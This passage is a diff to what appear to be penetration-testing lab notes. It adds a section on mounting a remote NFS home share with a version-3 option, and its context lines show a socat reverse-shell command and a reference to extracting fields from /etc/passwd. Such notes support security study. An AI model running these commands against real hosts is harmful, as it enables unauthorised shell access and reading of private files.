@@ -68,5 +68,21 @@ Using /etc/passwd, extract the user and home directory fields for all users for 
 
 `socat TCP4:10.11.1.22:443 EXEC:/bin/bash`  Send exec option to execute bash once connection is made
 
+## Mounting
+
+The issue is caused by different versions of nfs, here v4 and v3.
+
+As far as I have figured out, version 4 has the option to automatically re-set the permissions so one can use the mounted directory as-is and without permission issues.
+However, this is not always allowed.
+
+In such a case the mounting will be done with the nobody user, so no one can access those private files.
+
+
+Try mounting with the additional option:
+
+Code:
+
+`sudo mount -t nfs -o nolock,nfsvers=3 10.11.1.72:/home /tmp/home/`
+
 
 
